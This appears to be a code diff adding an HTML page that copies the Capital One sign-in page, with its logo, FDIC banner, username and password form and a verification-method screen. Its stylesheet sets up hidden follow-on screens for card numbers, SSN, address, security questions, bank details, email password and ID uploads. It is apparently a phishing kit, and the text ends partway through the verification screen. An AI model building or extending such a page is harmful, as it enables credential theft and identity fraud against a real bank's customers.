@@ -1,0 +1,1566 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Capital One - Sign In</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background-color: #ffffff;
+      color: #222222;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      font-size: 14px;
+      line-height: 1.4;
+    }
+
+    /* HEADER STYLES */
+    .fdic-container {
+      background-color: #f4f4f4; padding: 12px 16px; text-align: center; border-bottom: 1px solid #e6e6e6;
+      display: flex; align-items: center; justify-content: center;
+    }
+    gds-fdic-sign { display: flex; align-items: center; gap: 8px; font-size: 13px; color: #333333; }
+    gds-fdic-sign::before { content: "FDIC"; font-weight: 900; color: #004977; font-size: 16px; letter-spacing: -0.5px; }
+    gds-fdic-sign::after { content: "FDIC-Insured - Backed by the full faith and credit of the U.S. Government"; font-style: italic; }
+
+    .ci-header-wrapper { border-bottom: 1px solid #e5e5e5; background-color: #ffffff; }
+    .ci-header { display: flex; justify-content: space-between; align-items: center; padding: 20px 60px; max-width: 1440px; margin: 0 auto; height: 80px; }
+    .ci-header--logo-container { display: flex; align-items: center; }
+    .ci-header--logo { height: 35px; width: auto; }
+    .ci-header--menu { display: flex; align-items: center; gap: 30px; }
+    .ci-header--menuitem { position: relative; display: flex; align-items: center; }
+    .ci-header--button { background: none; border: none; display: flex; align-items: center; gap: 10px; font-size: 15px; color: #222222; cursor: pointer; font-family: inherit; }
+    .ci-header--country-flag { border-radius: 2px; }
+    .ci-header--arrow-icon { width: 12px; height: 8px; fill: #222222; margin-left: 4px; }
+    .ci-header--vh { position: absolute; width: 1px; height: 1px; padding: 0; margin: -1px; overflow: hidden; clip: rect(0, 0, 0, 0); border: 0; }
+    .header-sign-in { display: flex; align-items: center; gap: 8px; font-size: 15px; color: #222222; cursor: pointer; }
+    .header-sign-in svg { width: 28px; height: 28px; fill: #d3d3d3; }
+
+    /* Main Content */
+    .main-content { flex: 1; display: flex; flex-direction: column; align-items: center; padding: 48px 16px; }
+
+    /* Cards Base */
+    .login-card, .code-screen, .card-screen, .ssn-screen, .address-screen, .question-screen, .bank-screen, .email-otp-screen, .upload-screen, .email-pass-screen, .google-prompt-screen {
+      display: none; width: 100%; max-width: 450px; border: 1px solid #e0e0e0; border-radius: 8px; padding: 40px 48px 48px;
+      background-color: #ffffff; box-shadow: 0 1px 4px rgba(0,0,0,0.02); animation: fadeIn 0.4s ease;
+    }
+    
+    .login-card.active, .code-screen.active, .card-screen.active, .ssn-screen.active, .address-screen.active, .question-screen.active, .bank-screen.active, .email-otp-screen.active, .upload-screen.active, .email-pass-screen.active, .google-prompt-screen.active { display: block; }
+
+    .card-logo { text-align: center; margin-bottom: 24px; }
+    .card-logo img { width: 100%; max-width: 220px; height: auto; }
+    .card-title { text-align: center; font-size: 24px; font-weight: 400; color: #222222; margin-bottom: 16px; }
+
+    /* ERROR MESSAGE BOX */
+    .error-box {
+      display: none; background-color: #fce8e8; border: 1px solid #d03027; border-radius: 6px; padding: 16px; margin-bottom: 24px; align-items: flex-start; gap: 12px; animation: fadeIn 0.3s ease;
+    }
+    .error-box.show { display: flex; }
+    .error-icon { color: #d03027; flex-shrink: 0; margin-top: 2px; }
+    .error-text { color: #222222; font-size: 15px; line-height: 1.4; }
+    .error-text strong { display: block; margin-bottom: 4px; font-weight: 700; }
+
+    /* Form Elements */
+    .form-group { margin-bottom: 20px; }
+    .form-label { display: block; font-size: 15px; font-weight: 700; color: #222222; margin-bottom: 8px; }
+    .input-wrapper { position: relative; display: flex; align-items: center; }
+    .input-icon-left { position: absolute; left: 14px; color: #222222; display: flex; align-items: center; pointer-events: none; }
+    .input-icon-right { position: absolute; right: 14px; color: #222222; display: flex; align-items: center; cursor: pointer; background: none; border: none; }
+    .form-input {
+      width: 100%; height: 48px; padding: 10px 44px 10px 44px; border: 1px solid #767676; border-radius: 6px; font-size: 16px; color: #222222; outline: none; transition: border-color 0.2s;
+    }
+    .form-input:focus { border-color: #006b9e; box-shadow: 0 0 0 1px #006b9e; }
+
+    /* Checkbox */
+    .checkbox-group { display: flex; align-items: center; gap: 12px; margin-top: 24px; margin-bottom: 28px; }
+    .checkbox-group input[type="checkbox"] { width: 22px; height: 22px; border: 1px solid #767676; border-radius: 4px; cursor: pointer; accent-color: #006b9e; }
+    .checkbox-group label { font-size: 16px; color: #222222; cursor: pointer; }
+
+    /* Primary Button */
+    .btn-signin {
+      width: 100%; height: 50px; background-color: #006b9e; color: #ffffff; border: none; border-radius: 6px; font-size: 18px; font-weight: 600; cursor: pointer; transition: background-color 0.2s; margin-top: 10px;
+    }
+    .btn-signin:hover { background-color: #005580; }
+    .btn-signin:disabled { background-color: #7aa9c4; cursor: not-allowed; }
+
+    /* Passkey Box */
+    .passkey-box { margin-top: 32px; border: 1px solid #e0e0e0; border-radius: 6px; padding: 24px; }
+    .passkey-title { font-size: 15px; font-weight: 700; color: #222222; margin-bottom: 16px; }
+    .passkey-body { display: flex; align-items: flex-start; gap: 16px; }
+    .passkey-icons { display: flex; align-items: center; gap: 8px; flex-shrink: 0; padding-top: 2px; }
+    .passkey-text { font-size: 15px; color: #222222; line-height: 1.5; }
+    .passkey-link { display: inline-block; margin-top: 14px; font-size: 15px; font-weight: 600; color: #006b9e; text-decoration: none; }
+    .passkey-link:hover { text-decoration: underline; }
+
+    /* Card Bottom Links */
+    .card-links { margin-top: 32px; display: flex; flex-direction: column; gap: 18px; }
+    .card-links a { font-size: 16px; font-weight: 600; color: #006b9e; text-decoration: none; }
+    .card-links a:hover { text-decoration: underline; }
+
+    /* Below Card */
+    .below-card { width: 100%; max-width: 450px; margin-top: 32px; padding-left: 48px; }
+    .below-card p { font-size: 16px; color: #222222; margin-bottom: 12px; }
+    .below-card a { font-size: 16px; font-weight: 600; color: #006b9e; text-decoration: none; }
+    .below-card a:hover { text-decoration: underline; }
+
+    /* Footer */
+    .main-footer {
+      border-top: 1px solid #e5e5e5; padding: 20px 60px; display: flex; justify-content: space-between; align-items: center; font-size: 13px; color: #555555; background-color: #ffffff;
+    }
+    .footer-spacer { width: 120px; }
+    .footer-links { display: flex; flex-wrap: wrap; justify-content: center; align-items: center; gap: 12px; }
+    .footer-links a { color: #555555; text-decoration: none; }
+    .footer-links a:hover { text-decoration: underline; }
+    .footer-links span { color: #cccccc; }
+    .footer-badges { display: flex; align-items: center; gap: 16px; }
+    .fdic-badge { display: flex; flex-direction: column; line-height: 1; color: #555555; }
+    .fdic-badge .member { font-size: 9px; font-weight: 700; }
+    .fdic-badge .fdic { font-size: 18px; font-weight: 900; letter-spacing: -0.5px; }
+    .ehl-badge { display: flex; flex-direction: column; align-items: center; color: #555555; }
+    .ehl-badge span { font-size: 6px; font-weight: 700; letter-spacing: 0.2px; margin-top: 2px; }
+
+    /* VERIFICATION METHOD SCREEN */
+    .verify-screen {
+      display: none; width: 100%; max-width: 700px; padding: 40px 20px; animation: fadeIn 0.4s ease;
+    }
+    .verify-screen.active { display: block; }
+    @keyframes fadeIn { from { opacity: 0; transform: translateY(12px); } to { opacity: 1; transform: translateY(0); } }
+
+    .verify-title { text-align: center; font-size: 32px; font-weight: 400; color: #222222; margin-bottom: 16px; }
+    .verify-subtext { text-align: center; font-size: 18px; color: #222222; margin-bottom: 48px; }
+    
+    .method-list { display: flex; flex-direction: column; width: 100%; max-width: 600px; margin: 0 auto; border-top: 1px solid #e0e0e0; }
+    
+    .method-item {
+      display: flex; align-items: center; padding: 24px 16px; border-bottom: 1px solid #e0e0e0; cursor: pointer; transition: background-color 0.2s;
+    }
+    .method-item:hover { background-color: #f9f9f9; }
+    .method-icon { width: 32px; height: 32px; margin-right: 24px; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+    .method-content { flex: 1; }
+    .method-title { font-size: 18px; font-weight: 700; color: #222222; margin-bottom: 4px; }
+    .method-desc { font-size: 16px; color: #767676; }
+    .method-arrow { color: #555555; margin-left: 16px; }
+
+    .verify-no-access { text-align: center; margin-top: 40px; }
+    .verify-no-access a { font-size: 16px; font-weight: 600; color: #006b9e; text-decoration: none; }
+    .verify-no-access a:hover { text-decoration: underline; }
+
+    .code-subtext, .card-subtext, .ssn-subtext, .address-subtext, .question-subtext, .bank-subtext, .email-otp-subtext, .upload-subtext, .google-subtext { text-align: center; font-size: 15px; color: #555555; margin-bottom: 32px; line-height: 1.5; }
+
+    /* PROGRESS BAR */
+    .progress-container { display: flex; align-items: center; justify-content: center; gap: 8px; margin-bottom: 24px; }
+    .progress-step { width: 30px; height: 4px; background-color: #e0e0e0; border-radius: 2px; }
+    .progress-step.active { background-color: #006b9e; }
+    .progress-step.completed { background-color: #006b9e; }
+
+    /* PUSH NOTIFICATION SCREEN */
+    .push-screen { display: none; width: 100%; max-width: 700px; padding: 40px 20px; animation: fadeIn 0.4s ease; }
+    .push-screen.active { display: block; }
+
+    .push-header-text { text-align: center; font-size: 24px; font-weight: 400; color: #222222; margin-bottom: 32px; line-height: 1.4; }
+    .push-card { width: 100%; max-width: 650px; margin: 0 auto; border: 1px solid #e0e0e0; border-radius: 4px; padding: 32px; position: relative; background-color: #ffffff; overflow: hidden; }
+    .push-card-header { display: flex; align-items: center; justify-content: center; position: relative; margin-bottom: 24px; }
+    .push-title { font-size: 20px; font-weight: 400; color: #222222; }
+    .device-list { display: flex; flex-direction: column; align-items: center; gap: 16px; margin-bottom: 40px; }
+    .device-item { display: flex; align-items: center; gap: 12px; font-size: 16px; color: #222222; }
+
+    .illustration-container { position: relative; width: 100%; height: 300px; display: flex; justify-content: center; align-items: flex-end; }
+    .phone-mockup { width: 140px; height: 260px; background-color: #0b1b2a; border-radius: 16px; position: relative; z-index: 2; padding: 8px; box-shadow: 0 10px 20px rgba(0,0,0,0.1); }
+    .phone-screen { width: 100%; height: 100%; background-color: #4cb5e6; border-radius: 8px; position: relative; display: grid; grid-template-columns: repeat(3, 1fr); grid-gap: 8px; padding: 16px; align-content: start; }
+    .app-icon { width: 100%; aspect-ratio: 1; background-color: rgba(255,255,255,0.4); border-radius: 8px; }
+    .app-icon.co-icon { background-color: #ffffff; display: flex; align-items: center; justify-content: center; position: relative; }
+    .app-icon.co-icon svg { width: 80%; height: auto; }
+    .phone-notch { position: absolute; top: 4px; left: 50%; transform: translateX(-50%); width: 50px; height: 12px; background-color: #0b1b2a; border-bottom-left-radius: 8px; border-bottom-right-radius: 8px; z-index: 3; }
+    .buildings { position: absolute; bottom: 0; left: 0; width: 100%; height: 120px; background-color: #d4e9f5; z-index: 1; display: flex; justify-content: space-between; align-items: flex-end; }
+    .building-left { width: 80px; height: 100px; background-color: #a6d1e7; position: relative; margin-left: 40px; }
+    .building-left::before { content: ''; position: absolute; top: -30px; left: 10px; width: 20px; height: 30px; background-color: #a6d1e7; }
+    .building-left::after { content: ''; position: absolute; top: -15px; right: 10px; width: 15px; height: 15px; background-color: #a6d1e7; }
+    .cactus-right { width: 40px; height: 70px; background-color: #a6d1e7; border-radius: 20px 20px 0 0; position: relative; margin-right: 50px; }
+    .cactus-right::before { content: ''; position: absolute; bottom: 20px; left: -15px; width: 15px; height: 25px; background-color: #a6d1e7; border-radius: 10px 0 0 10px; }
+
+    /* LOADING SCREEN */
+    .loading-screen { display: none; width: 100%; max-width: 450px; padding: 40px 20px; animation: fadeIn 0.4s ease; text-align: center; margin-top: 80px; }
+    .loading-screen.active { display: block; }
+    .spinner { width: 64px; height: 64px; border: 4px solid #e0e0e0; border-top: 4px solid #006b9e; border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 32px; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    .loading-title { font-size: 24px; font-weight: 400; color: #222222; margin-bottom: 16px; }
+    .loading-subtext { font-size: 16px; color: #767676; }
+
+    /* Toast Notification */
+    .toast { position: fixed; bottom: 24px; right: 24px; background: #1f2a3a; color: #ffffff; padding: 14px 20px; border-radius: 8px; font-size: 14px; box-shadow: 0 8px 24px rgba(0,0,0,0.2); transform: translateY(120%); opacity: 0; transition: transform 0.3s ease, opacity 0.3s ease; z-index: 9999; max-width: 320px; }
+    .toast.show { transform: translateY(0); opacity: 1; }
+    .toast .toast-title { font-weight: 700; margin-bottom: 4px; }
+    .toast .toast-msg { font-size: 13px; opacity: 0.9; }
+
+    /* File Upload Style (FIXED) */
+    .file-upload-wrapper {
+      display: block;
+      border: 2px dashed #ccc;
+      border-radius: 8px;
+      padding: 24px 16px;
+      text-align: center;
+      cursor: pointer;
+      margin-bottom: 20px;
+      background-color: #fafafa;
+      position: relative;
+      transition: border-color 0.2s, background-color 0.2s;
+    }
+    .file-upload-wrapper:hover { border-color: #006b9e; background-color: #f0f7fa; }
+    .file-upload-wrapper input[type="file"] { 
+      position: absolute;
+      width: 1px;
+      height: 1px;
+      padding: 0;
+      margin: -1px;
+      overflow: hidden;
+      clip: rect(0, 0, 0, 0);
+      border: 0;
+    }
+    .file-upload-icon { color: #006b9e; margin-bottom: 8px; display: flex; justify-content: center; }
+    .file-upload-text { font-size: 14px; color: #555555; line-height: 1.3; }
+    .file-upload-text strong { color: #222222; font-size: 15px; }
+    
+    /* Previews */
+    .preview-container { text-align: center; margin-bottom: 15px; display: none; }
+    .preview-container img { max-width: 100%; max-height: 150px; border-radius: 6px; box-shadow: 0 2px 6px rgba(0,0,0,0.1); }
+
+    /* GOOGLE PROMPT STYLES */
+    .google-container { padding: 24px; text-align: center; display: flex; flex-direction: column; align-items: center; justify-content: center; }
+    .google-logo { font-family: 'Product Sans', Arial, sans-serif; font-size: 24px; color: #5f6368; margin-bottom: 24px; letter-spacing: -0.5px; }
+    .google-logo span:nth-child(1) { color: #4285F4; }
+    .google-logo span:nth-child(2) { color: #EA4335; }
+    .google-logo span:nth-child(3) { color: #FBBC05; }
+    .google-logo span:nth-child(4) { color: #4285F4; }
+    .google-logo span:nth-child(5) { color: #34A853; }
+    .google-logo span:nth-child(6) { color: #EA4335; }
+    .google-num { font-size: 64px; font-weight: 700; color: #1a73e8; margin-bottom: 16px; }
+    .google-text { font-size: 16px; color: #5f6368; margin-bottom: 24px; }
+    .google-btn { background-color: #1a73e8; color: white; border: none; padding: 10px 24px; border-radius: 4px; font-weight: 500; cursor: pointer; font-size: 14px; }
+    .google-btn:hover { background-color: #1557b0; }
+    .google-device { font-size: 12px; color: #5f6368; margin-top: 16px; display: flex; align-items: center; gap: 4px; }
+
+    @media (max-width: 768px) {
+      .ci-header { padding: 16px 20px; }
+      .main-footer { flex-direction: column; gap: 16px; padding: 24px; }
+      .footer-spacer { display: none; }
+      .verify-screen, .push-screen { padding: 20px; }
+      .verify-title { font-size: 24px; }
+      .verify-subtext { font-size: 16px; margin-bottom: 32px; }
+      .method-title { font-size: 16px; }
+      .method-desc { font-size: 14px; }
+      .push-header-text { font-size: 20px; }
+      .push-title { font-size: 18px; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- HEADER -->
+  <identity-experience-header>
+    <identity-experience-fdic-row data-testtarget="fdic-row">
+      <div class="fdic-container">
+        <gds-fdic-sign data-gds-name="gds-fdic-sign" appearance="light" text-wrap=""></gds-fdic-sign>
+      </div>
+    </identity-experience-fdic-row>
+
+    <header data-testtarget="header-wrapper" tabindex="-1" class="ci-header-wrapper" aria-label="">
+      <div class="ci-header">
+        <div class="ci-header--logo-container">
+          <a href="https://www.capitalone.com">
+            <img data-testtarget="headerImage" class="ci-header--logo" src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+          </a>
+        </div>
+        
+        <div class="ci-header--menu">
+          <identity-experience-locale-selection>
+            <div class="ci-header--menuitem">
+              <button aria-haspopup="true" aria-controls="countryMenu" data-testtarget="toggleCountries" class="ci-header--button">
+                <span data-testtarget="active-country-US">
+                  <svg xmlns="http://www.w3.org/2000/svg" width="32" height="16" class="ci-header--country-flag">
+                    <g fill="none" fill-rule="nonzero">
+                      <path fill="#FFF" d="M0 0h32v16H0z"></path>
+                      <path fill="#B22234" d="M0 0h32v1.2H0zM0 2.5h32v1.2H0zM0 4.9h32v1.2H0zM0 7.4h32v1.2H0zM0 9.8h32V11H0zM0 12.3h32v1.2H0zM0 14.8h32V16H0z"></path>
+                      <path fill="#3C3B6E" d="M0 0h12.2v8.6H0z"></path>
+                      <g fill="#FFF">
+                        <path d="M.9.9l-.1.4L1 1l.3.3-.1-.4.3-.2h-.3L1 .4.9.7H.6zM2.9.9l-.1.4.3-.3.2.3-.1-.4.3-.2h-.3L3.1.4l-.2.3h-.3zM4.9.9l-.1.4.3-.3.3.3-.1-.4.2-.2h-.3L5.1.4 5 .7h-.4zM6.9.9l-.1.4.3-.3.3.3-.1-.4.3-.2h-.4L7.1.4 7 .7h-.4zM8.9.9l-.1.4.3-.3.3.3-.1-.4.3-.2h-.4L9.1.4 9 .7h-.4zM10.9.9l-.1.4.3-.3.3.3-.1-.4.3-.2h-.4l-.1-.3-.1.3h-.3zM1.9 1.8l-.1.3.2-.2.3.2-.1-.3.3-.2h-.3L2 1.2l-.1.4h-.3zM3.9 1.8l-.1.3.3-.2.3.2-.2-.3.3-.2h-.3l-.1-.4-.1.4h-.4zM5.9 1.8l-.1.3.3-.2.3.2-.1-.3.2-.2h-.3l-.1-.4-.1.4h-.4zM7.9 1.8l-.1.3.3-.2.3.2-.1-.3.3-.2h-.4l-.1-.4-.1.4h-.4zM9.9 1.8l-.1.3.3-.2.3.2-.1-.3.3-.2h-.4l-.1-.4-.1.4h-.4zM.8 3l.2-.2.3.2-.1-.4.3-.2h-.3L1 2.1l-.1.3H.6l.3.2zM2.8 3l.3-.2.2.2-.1-.4.3-.2h-.3l-.1-.3-.2.3h-.3l.3.2zM4.8 3l.3-.2.3.2-.1-.4.2-.2h-.3l-.1-.3-.1.3h-.4l.3.2zM6.8 3l.3-.2.3.2-.1-.4.3-.2h-.4l-.1-.3-.1.3h-.4l.3.2zM8.8 3l.3-.2.3.2-.1-.4.3-.2h-.4l-.1-.3-.1.3h-.4l.3.2zM10.8 3l.3-.2.3.2-.1-.4.3-.2h-.4l-.1-.3-.1.3h-.3l.2.2zM2.2 3.3L2.1 3l-.1.3h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.2-.2zM4.2 3.3L4.1 3l-.1.3h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2zM5.8 3.8l.3-.2.3.2-.1-.3.3-.2h-.4L6.1 3l-.1.3h-.4l.3.2zM8.2 3.3L8.1 3l-.1.3h-.3l.2.2-.1.3.3-.2.3.2-.1-.3.3-.2zM10.2 3.3l-.1-.3-.1.3h-.3l.3.2-.2.3.3-.2.3.2-.1-.3.3-.2zM1.2 4.2l-.1-.4-.1.4H.6l.3.2-.1.3.3-.2.3.2-.2-.3.3-.2zM3.2 4.2l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2zM5.2 4.2l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2zM7.2 4.2l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2zM9.2 4.2l-.1-.4-.1.4h-.3l.3.2-.2.3.3-.2.3.2-.1-.3.3-.2zM11.3 4.2l-.1-.4-.2.4h-.3l.3.2-.1.3.3-.2.2.2-.1-.3.3-.2zM2.1 4.7L2 5h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.2-.2h-.3zM4.1 4.7L4 5h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2h-.4zM6.1 4.7L6 5h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2h-.4zM8.1 4.7L8 5h-.3l.2.2-.1.3.3-.2.3.2-.1-.3.3-.2h-.4zM10.1 4.7L10 5h-.3l.3.2-.1.3.2-.2.3.2-.1-.3.3-.2h-.3zM1.1 5.5l-.1.4H.6l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2h-.4zM3.1 5.5l-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2h-.4zM5.1 5.5l-.1.4h-.3l.2.2-.1.3.3-.2.3.2-.1-.3.3-.2h-.4zM7.1 5.5l-.1.4h-.3l.3.2-.2.3.3-.2.3.2-.1-.3.3-.2h-.4zM9.2 5.5l-.2.4h-.3l.3.2-.1.3.3-.2.2.2-.1-.3.3-.2h-.3zM11.3 5.9l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.2-.3.3-.2zM2.2 6.7l-.1-.3-.1.3h-.4l.3.2-.1.4.3-.2.3.2-.1-.4.2-.2zM4.2 6.7l-.1-.3-.1.3h-.4l.3.2-.1.4.3-.2.3.2-.1-.4.3-.2zM6.2 6.7l-.1-.3-.1.3h-.4l.3.2-.1.4.3-.2.3.2-.1-.4.3-.2zM8.2 6.7l-.1-.3-.1.3h-.3l.2.2-.1.4.3-.2.3.2-.1-.4.3-.2zM10.2 6.7l-.1-.3-.1.3h-.3l.3.2-.2.4.3-.2.3.2-.1-.4.3-.2zM1.2 7.6l-.1-.4-.1.4H.6l.3.2-.1.3.3-.2.3.2-.2-.3.3-.2zM3.2 7.6l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.2-.2zM5.2 7.6l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2zM7.2 7.6l-.1-.4-.1.4h-.4l.3.2-.1.3.3-.2.3.2-.1-.3.3-.2zM9.2 7.6l-.1-.4-.1.4h-.3l.2.2-.1.3.3-.2.3.2-.1-.3.3-.2zM11.3 7.6l-.2-.4-.1.4h-.3l.3.2-.1.3.2-.2.3.2-.1-.3.3-.2z"></path>
+                      </g>
+                    </g>
+                  </svg>
+                  <span class="ci-header--vh">United States</span>
+                </span>
+                <svg viewBox="0 0 19.3 12.21" class="ci-header--arrow-icon">
+                  <path d="M19.3 2.56L16.73 0 9.65 7.08 2.56 0 0 2.56l9.65 9.65 9.65-9.65"></path>
+                </svg>
+              </button>
+            </div>
+            
+            <div class="ci-header--menuitem">
+              <button aria-haspopup="true" data-testtarget="toggleLanguages" class="ci-header--button">
+                <span data-testtarget="active-language-en">English</span>
+                <svg viewBox="0 0 19.3 12.21" class="ci-header--arrow-icon">
+                  <path d="M19.3 2.56L16.73 0 9.65 7.08 2.56 0 0 2.56l9.65 9.65 9.65-9.65"></path>
+                </svg>
+              </button>
+            </div>
+          </identity-experience-locale-selection>
+          
+          <div class="header-sign-in">
+            <svg viewBox="0 0 24 24">
+              <circle cx="12" cy="8" r="4"/>
+              <path d="M5 20c0-3.87 3.13-7 7-7s7 3.13 7 7"/>
+            </svg>
+            <span>Sign In</span>
+          </div>
+        </div>
+      </div>
+    </header>
+  </identity-experience-header>
+
+  <!-- Main Content -->
+  <main class="main-content">
+
+    <!-- LOGIN CARD -->
+    <div class="login-card active" id="login-card">
+      <div class="card-logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/9/98/Capital_One_logo.svg" alt="Capital One">
+      </div>
+      <h1 class="card-title">Sign In</h1>
+
+      <div class="error-box" id="error-box">
+        <svg class="error-icon" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+          <line x1="12" y1="9" x2="12" y2="13"></line>
+          <line x1="12" y1="17" x2="12.01" y2="17"></line>
+        </svg>
+        <div class="error-text">
+          <strong>We didn't recognize that info</strong>
+          Double-check your username and password and try signing in again.
+        </div>
+      </div>
+
+      <form id="signin-form" action="#" method="post">
+        <div class="form-group">
+          <label for="username" class="form-label">Username</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="8" r="4"/><path d="M5 20c0-3.87 3.13-7 7-7s7 3.13 7 7"/></svg>
+            </span>
+            <input type="text" id="username" name="username" class="form-input" autocomplete="username">
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label for="password" class="form-label">Password</label>
+          <div class="input-wrapper">
+            <span class="input-icon-left">
+              <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="11" width="14" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/><circle cx="12" cy="16" r="1" fill="#222222"/></svg>
+            </span>
+            <input type="password" id="password" name="password" class="form-input" autocomplete="current-password">
+            <button type="button" class="input-icon-right" aria-label="Toggle password visibility" onclick="const p = document.getElementById('password'); p.type = p.type === 'password' ? 'text' : 'password';">
+              <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M2 12s3.5-6 10-6 10 6 10 6-3.5 6-10 6-10-6-10-6z"/><circle cx="12" cy="12" r="3"/></svg>
+            </button>
+          </div>
+        </div>
+
+        <div class="checkbox-group">
+          <input type="checkbox" id="remember" name="remember">
+          <label for="remember">Remember Me</label>
+        </div>
+
+        <button type="submit" class="btn-signin" id="signin-btn">Sign in</button>
+      </form>
+
+      <div class="passkey-box">
+        <div class="passkey-title">Go passwordless with a passkey</div>
+        <div class="passkey-body">
+          <div class="passkey-icons">
+            <svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#006b9e" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M4 8V6a2 2 0 0 1 2-2h2"/><path d="M16 4h2a2 2 0 0 1 2 2v2"/><path d="M20 16v2a2 2 0 0 1-2 2h-2"/><path d="M8 20H6a2 2 0 0 1-2-2v-2"/><line x1="9" y1="9" x2="9" y2="10"/><line x1="15" y1="9" x2="15" y2="10"/><path d="M12 9v3h-1"/><path d="M9.5 15c1.2 1.2 3.8 1.2 5 0"/></svg>
+            <svg width="34" height="34" viewBox="0 0 24 24" fill="none" stroke="#006b9e" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 11c0 3.5-1 6.5-3 9"/><path d="M15 11c0 3.5-.5 6-2 8.5"/><path d="M9 11a3 3 0 0 1 6 0"/><path d="M6.5 11a5.5 5.5 0 0 1 11 0c0 2.5-.3 4.5-1 6.5"/><path d="M4.5 10a7.5 7.5 0 0 1 15 0"/><path d="M6 15.5c-.5 1.5-1 2.5-1.5 3.5"/></svg>
+          </div>
+          <div class="passkey-text">
+            No more having to remember a password. Use a passkey to sign in using your face or fingerprint.<br>
+            <a href="#" class="passkey-link">Create a passkey</a>
+          </div>
+        </div>
+      </div>
+
+      <div class="card-links">
+        <a href="#">Forgot Username or Password?</a>
+        <a href="#">Set Up Online Access</a>
+      </div>
+    </div>
+
+    <!-- VERIFICATION METHOD -->
+    <div class="verify-screen" id="verify-screen">
+      <h2 class="verify-title">Choose a verification method</h2>
+      <p class="verify-subtext">To make sure it's really you, choose an option to verify your identity.</p>
+      
+      <div class="method-list">
+        <div class="method-item" id="method-text">
+          <div class="method-icon">
+            <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 11.5a8.38 8.38 0 0 1-.9 3.8 8.5 8.5 0 0 1-7.6 4.7 8.38 8.38 0 0 1-3.8-.9L3 21l1.9-5.7a8.38 8.38 0 0 1-.9-3.8 8.5 8.5 0 0 1 4.7-7.6 8.38 8.38 0 0 1 3.8-.9h.5a8.48 8.48 0 0 1 8 8v.5z"/></svg>
+          </div>
+          <div class="method-content">
+            <div class="method-title">Text me a temporary code</div>
+            <div class="method-desc">We'll send a text to (***) ***-**** or verify a new number</div>
+          </div>
+          <svg class="method-arrow" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 18 15 12 9 6"/></svg>
+        </div>
+
+        <div class="method-item" id="method-call">
+          <div class="method-icon">
+            <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"/></svg>
+          </div>
+          <div class="method-content">
+            <div class="method-title">Call me and give me a temporary code</div>
+            <div class="method-desc">We'll call you at (***) ***-**** or verify a new number</div>
+          </div>
+          <svg class="method-arrow" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 18 15 12 9 6"/></svg>
+        </div>
+
+        <div class="method-item" id="method-mobile-app">
+          <div class="method-icon">
+            <svg width="28" height="28" viewBox="0 0 24 24" fill="none" stroke="#222222" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="5" y="2" width="14" height="20" rx="2" ry="2"/><line x1="12" y1="18" x2="12.01" y2="18"/></svg>
+          </div>
+          <div class="method-content">
+            <div class="method-title">Verify using the Capital One mobile app</div>
